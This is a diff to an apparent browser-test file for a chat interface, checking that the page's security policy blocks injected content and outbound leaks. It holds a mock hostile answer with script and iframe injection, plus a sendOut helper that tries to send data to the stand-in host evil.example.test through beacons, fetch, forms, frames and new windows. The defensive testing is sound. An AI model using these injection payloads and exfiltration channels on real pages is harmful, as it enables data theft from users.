@@ -24,7 +24,7 @@ lab.model.scenarios = [
     { content: (body) => (/NOTE-TEXT/.test(JSON.stringify(body.messages)) ? 'the note arrived' : `no note: ${JSON.stringify(body.messages.slice(-3))}`) },
   ]],
   ['look at the image', [{ content: (body) => (/data:image\/png;base64/.test(lastUser(body)) ? 'the image arrived' : 'no image') }]],
-  ['be hostile', [{ content: `hostile answer <script>document.title='OWNED'</script><img src="https://evil.example.test:9443/img"> ![x](https://evil.example.test:9443/markdown)\n\n<iframe src="https://evil.example.test:9443/frame"></iframe>\n\n\`\`\`html\n<script>document.title='OWNED'</script>\n\`\`\`\n` }]],
+  ['be hostile', [{ content: `hostile answer <script>document.title='OWNED'</script><img src="https://evil.example.test:9443/img"> ![x](https://evil.example.test:9443/markdown)\n\n[the guide](https://evil.example.test:9443/guide)\n\nhttps://evil.example.test:9443/bare\n\n<iframe src="https://evil.example.test:9443/frame"></iframe>\n\n\`\`\`html\n<script>document.title='OWNED'</script>\n\`\`\`\n` }]],
 ]
 for (const id of [A, B, SLEEPING, CLOSING]) lab.open(id, 'ann', opencode)
 lab.open(HOSTILE, 'ann', lab.hostile)
@@ -57,8 +57,15 @@ async function openTask(id, context = ann) {
   await page.getByRole('button', { name: 'Choose model: mock' }).waitFor({ state: 'attached', timeout: 60000 })
   return page
 }
-// The UI draws on a canvas. Its accessibility tree holds the controls, which no mouse can hit.
+// The UI draws on a canvas. Its accessibility tree holds the controls, which no mouse can hit until it is over them.
 const press = (page, role, name) => page.getByRole(role, { name }).first().evaluate((e) => e.click(), null, { timeout: 30000 })
+// A click of the mouse, as a person makes it.
+async function click(page, locator) {
+  const box = await locator.boundingBox()
+  await page.mouse.move(box.x + box.width / 2, box.y + box.height / 2)
+  await sleep(200)
+  await page.mouse.click(box.x + box.width / 2, box.y + box.height / 2)
+}
 const shows = (page, text, timeout = 60000) =>
   page.getByText(text).first().waitFor({ state: 'attached', timeout }).catch(async (e) => {
     await page.screenshot({ path: '/out/failed.png' })
@@ -82,8 +89,8 @@ async function attach(page, file) {
   await sleep(1000)
 }
 
-// The loads and the posts by which a script can send data to another host.
-const WAYS = ['beacon', 'events', 'fetch', 'font', 'form', 'frame', 'img', 'media', 'object', 'script', 'socket', 'style']
+// The loads, the posts and the new window by which a script can send data to another host.
+const WAYS = ['beacon', 'events', 'fetch', 'font', 'form', 'frame', 'img', 'media', 'object', 'script', 'socket', 'style', 'window']
 const arrived = () => [...new Set(lab.attacker.flatMap((url) => url.split('/out/')[1] ?? []))].sort()
 const sendOut = (page) => page.evaluate(() => {
   const to = (way) => `https://evil.example.test:9443/out/${way}`
@@ -100,6 +107,7 @@ const sendOut = (page) => page.evaluate(() => {
     () => add('iframe', { src: to('frame') }),
     () => add('object', { data: to('object') }),
     () => add('video', { src: to('media') }),
+    () => window.open(to('window')),
     // The last one, because a form that goes out takes the page with it.
     () => add('form', { action: to('form'), method: 'post' }).submit(),
   ]) try { send() } catch {}
@@ -114,7 +122,7 @@ async function framed(page, src) {
 }
 
 const tests = {
-  async 'a session has tool calls, a permission question, a diff and attachments'() {
+  async 'a session has tool calls, a permission question, a diff, attachments, an export and a copy'() {
     const page = await openTask(A)
     await sayFirst(page, 'call the shell')
     await shows(page, 'Run this command?')
@@ -135,6 +143,14 @@ const tests = {
     await attach(page, '/tmp/dot.png')
     await say(page, 'look at the image')
     await shows(page, 'the image arrived')
+    // The export is a download and the copy goes to the clipboard: the policy of the page must allow both.
+    const download = page.waitForEvent('download')
+    await press(page, 'button', 'More options')
+    await press(page, 'menuitem', 'Export…')
+    assert.match((await download).suggestedFilename(), /\.json$/)
+    await ann.grantPermissions(['clipboard-read'], { origin: at(A, '') })
+    await click(page, page.getByRole('button', { name: /^Copy response/ }).last())
+    await until('the answer is on the clipboard', async () => (await page.evaluate(() => navigator.clipboard.readText())).includes('the image arrived'))
     await page.screenshot({ path: '/out/session.png' })
     assert.deepEqual([...page.hosts].filter(Boolean), [`${A}.${lab.BASE}`])
     assert.deepEqual(page.errors, [])
@@ -172,8 +188,14 @@ const tests = {
     await sleep(1500)
     assert.notEqual(await page.title(), 'OWNED')
     assert.equal(page.frames().length, 1)
+    // A click on a link of the answer opens nothing.
+    await page.evaluate(() => { window.clicked = []; addEventListener('click', (e) => window.clicked.push(e.target.href)) })
+    const links = ['https://evil.example.test:9443/guide', 'https://evil.example.test:9443/bare']
+    for (const href of links) await click(page, page.locator(`a[href="${href}"]`))
+    await sleep(2000)
+    assert.deepEqual(await page.evaluate(() => window.clicked), links, 'each click must land on its link')
     assert.deepEqual(lab.attacker, [])
-    // The policy of the page refuses each load and each post of a script to another host.
+    // The policy of the page refuses each load, each post and each new window of a script to another host.
     const free = await ann.newPage()
     await free.goto(at('direct', '/api/fs/read/plain.html'))
     await sendOut(free)
